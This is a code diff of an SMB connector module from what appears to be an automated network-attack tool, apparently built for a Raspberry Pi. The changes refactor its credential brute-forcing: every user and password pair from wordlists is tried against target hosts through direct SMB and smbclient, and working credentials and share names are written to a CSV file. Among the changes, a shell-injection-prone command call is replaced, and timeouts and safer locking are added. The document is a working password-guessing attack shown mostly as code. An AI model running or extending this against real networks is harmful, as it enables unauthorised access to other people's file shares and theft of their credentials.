@@ -13,6 +13,7 @@ from queue import Queue
 from shared import SharedData
 from logger import Logger
 from actions.connector_utils import CredentialChecker
+from actions.credential_engine import load_active_wordlists, run_credential_attempts
 
 # Configure the logger
 logger = Logger(name="smb_connector.py", level=logging.DEBUG)
@@ -88,10 +89,9 @@ class SMBConnector:
         # when an attack action actually runs (saves ~44 MB RSS; measured 111MB->67MB startup on this box).
         self.scan = None
 
-        self.users = open(shared_data.usersfile, "r").read().splitlines()
-        self.passwords = open(shared_data.passwordsfile, "r").read().splitlines()
+        self.users, self.passwords = load_active_wordlists(shared_data)
 
-        self.lock = threading.Lock()
+        self.lock = threading.RLock()
         self.smbfile = shared_data.smbfile
         # If the file doesn't exist, it will be created
         if not os.path.exists(self.smbfile):
@@ -99,6 +99,7 @@ class SMBConnector:
             with open(self.smbfile, "w") as f:
                 f.write("MAC Address,IP Address,Hostname,Share,User,Password,Port\n")
         self.results = []  # List to store results temporarily
+        self._pending_results = []
         self.queue = Queue()
         self.console = Console()
 
@@ -140,20 +141,25 @@ class SMBConnector:
         """
         Attempt to list shares using smbclient -L command.
         """
-        command = f'smbclient -L {adresse_ip} -U {user}%{password}'
+        command = ['smbclient', '-L', str(adresse_ip), '-U', f'{user}%{password}']
         try:
-            process = Popen(command, shell=True, stdout=PIPE, stderr=PIPE)
-            stdout, stderr = process.communicate()
+            process = Popen(command, stdout=PIPE, stderr=PIPE)
+            try:
+                stdout, stderr = process.communicate(timeout=30)
+            except Exception:
+                process.kill()
+                process.communicate()
+                return []
             if b"Sharename" in stdout:
                 logger.info(f"Successful authentication for {adresse_ip} with user '{user}' & password '{password}' using smbclient -L") 
-                logger.info(stdout.decode())
-                shares = self.parse_shares(stdout.decode())
+                logger.info(stdout.decode(errors="replace"))
+                shares = self.parse_shares(stdout.decode(errors="replace"))
                 return shares
             else:
                 logger.error(f"Failed authentication for {adresse_ip} with user '{user}' & password '{password}' using smbclient -L")
                 return []
         except Exception as e:
-            logger.error(f"Error executing command '{command}': {e}")
+            logger.error(f"Error executing smbclient for {adresse_ip}: {e}")
             return []
 
     def parse_shares(self, smbclient_output):
@@ -169,97 +175,96 @@ class SMBConnector:
                     shares.append(parts[0])
         return shares
 
-    def worker(self, progress, task_id, success_flag):
-        """
-        Worker thread to process items in the queue.
-        """
-        while not self.queue.empty():
-            if self.shared_data.orchestrator_should_exit:
-                logger.info("Orchestrator exit signal received, stopping worker thread.")
-                break
-
-            adresse_ip, user, password, mac_address, hostname, port = self.queue.get()
-            shares = self.smb_connect(adresse_ip, user, password)
-            if shares:
-                with self.lock:
-                    for share in shares:
-                        if share not in IGNORED_SHARES:
-                            self.results.append([mac_address, adresse_ip, hostname, share, user, password, port])
-                            logger.success(f"Found credentials for IP: {adresse_ip} | User: {user} | Share: {share}")
-                    self.save_results()
-                    self.removeduplicates()
-                    success_flag[0] = True
-            self.queue.task_done()
-            progress.update(task_id, advance=1)
+    def _record_success(self, mac_address, adresse_ip, hostname, user, password, port, shares):
+        with self.lock:
+            for share in shares:
+                if share not in IGNORED_SHARES:
+                    entry = [mac_address, adresse_ip, hostname, share, user, password, port]
+                    self.results.append(entry)
+                    self._pending_results.append(entry)
+                    logger.success(f"Found credentials for IP: {adresse_ip} | User: {user} | Share: {share}")
+            self.save_results()
+            self.removeduplicates()
 
     def run_bruteforce(self, adresse_ip, port):
         self.load_scan_file()  # Reload the scan file to get the latest IPs and ports
 
-        mac_address = self.scan.loc[self.scan['IPs'] == adresse_ip, 'MAC Address'].values[0]
-        hostname = self.scan.loc[self.scan['IPs'] == adresse_ip, 'Hostnames'].values[0]
+        rows = self.scan[self.scan['IPs'] == adresse_ip]
+        if rows.empty:
+            logger.warning(f"IP {adresse_ip} not present in scan cache; skipping SMB bruteforce")
+            return False, []
+        mac_address = rows['MAC Address'].values[0]
+        hostname = rows['Hostnames'].values[0]
 
-        total_tasks = len(self.users) * len(self.passwords)
-        
-        for user in self.users:
-            for password in self.passwords:
-                if self.shared_data.orchestrator_should_exit:
-                    logger.info("Orchestrator exit signal received, stopping bruteforce task addition.")
-                    return False, []
-                self.queue.put((adresse_ip, user, password, mac_address, hostname, port))
+        self.results = []
+        self._pending_results = []
+        self.users, self.passwords = load_active_wordlists(self.shared_data)
 
-        success_flag = [False]
-        threads = []
-        
-        with Progress(SpinnerColumn(), TextColumn("[progress.description]{task.description}"), BarColumn(), TextColumn("[progress.percentage]{task.percentage:>3.0f}%")) as progress:
-            task_id = progress.add_task("[cyan]Bruteforcing SMB...", total=total_tasks)
-            
-            for _ in range(40):  # Adjust the number of threads based on the RPi Zero's capabilities
-                t = threading.Thread(target=self.worker, args=(progress, task_id, success_flag))
-                t.start()
-                threads.append(t)
+        def direct_attempt(user, password):
+            shares = self.smb_connect(adresse_ip, user, password)
+            return bool(shares), shares
 
-            while not self.queue.empty():
-                if self.shared_data.orchestrator_should_exit:
-                    logger.info("Orchestrator exit signal received, stopping bruteforce.")
-                    while not self.queue.empty():
-                        self.queue.get()
-                        self.queue.task_done()
-                    break
-
-            self.queue.join()
-
-            for t in threads:
-                t.join()
+        first = run_credential_attempts(
+            self.shared_data,
+            "smb",
+            adresse_ip,
+            self.users,
+            self.passwords,
+            direct_attempt,
+            on_success=lambda user, password, shares: self._record_success(
+                mac_address, adresse_ip, hostname, user, password, port, shares
+            ),
+            stop_on_first_success=False,
+            log=logger,
+        )
+        success = bool(first.get("success"))
 
         # If no success with direct SMB connection, try smbclient -L
-        if not success_flag[0]:
+        if not success:
             logger.info(f"No successful authentication with direct SMB connection. Trying smbclient -L for {adresse_ip}")
-            for user in self.users:
-                for password in self.passwords:
-                    progress.update(task_id, advance=1)
-                    shares = self.smbclient_l(adresse_ip, user, password)
-                    if shares:
-                        with self.lock:
-                            for share in shares:
-                                if share not in IGNORED_SHARES:
-                                    self.results.append([mac_address, adresse_ip, hostname, share, user, password, port])
-                                    logger.success(f"(SMB) Found credentials for IP: {adresse_ip} | User: {user} | Share: {share} using smbclient -L")
-                                    self.save_results()
-                                    self.removeduplicates()
-                                    success_flag[0] = True
-                    if self.shared_data.timewait_smb > 0:
-                        time.sleep(self.shared_data.timewait_smb)  # Wait for the specified interval before the next attempt
+            timewait = 0.0
+            try:
+                timewait = float(getattr(self.shared_data, "timewait_smb", 0) or 0)
+            except (TypeError, ValueError):
+                timewait = 0.0
 
-        return success_flag[0], self.results  # Return True and the list of successes if at least one attempt was successful
+            def fallback_attempt(user, password):
+                shares = self.smbclient_l(adresse_ip, user, password)
+                if timewait > 0:
+                    time.sleep(timewait)
+                return bool(shares), shares
+
+            second = run_credential_attempts(
+                self.shared_data,
+                "smb_smbclient",
+                adresse_ip,
+                self.users,
+                self.passwords,
+                fallback_attempt,
+                on_success=lambda user, password, shares: self._record_success(
+                    mac_address, adresse_ip, hostname, user, password, port, shares
+                ),
+                stop_on_first_success=False,
+                log=logger,
+            )
+            success = bool(second.get("success"))
+
+        with self.lock:
+            self.save_results()
+            self.removeduplicates()
+            results = list(self.results)
+        return success, results  # Return True and the list of successes if at least one attempt was successful
 
     def save_results(self):
         """
         Save the results of successful connection attempts to a CSV file.
         """
         import pandas as pd  # lazy: keeps ~44MB pandas out of RAM until an attack action runs
-        df = pd.DataFrame(self.results, columns=['MAC Address', 'IP Address', 'Hostname', 'Share', 'User', 'Password', 'Port'])
+        if not self._pending_results:
+            return
+        df = pd.DataFrame(self._pending_results, columns=['MAC Address', 'IP Address', 'Hostname', 'Share', 'User', 'Password', 'Port'])
         df.to_csv(self.smbfile, index=False, mode='a', header=not os.path.exists(self.smbfile))
-        self.results = []  # Reset temporary results after saving
+        self._pending_results.clear()
 
     def removeduplicates(self):
         """
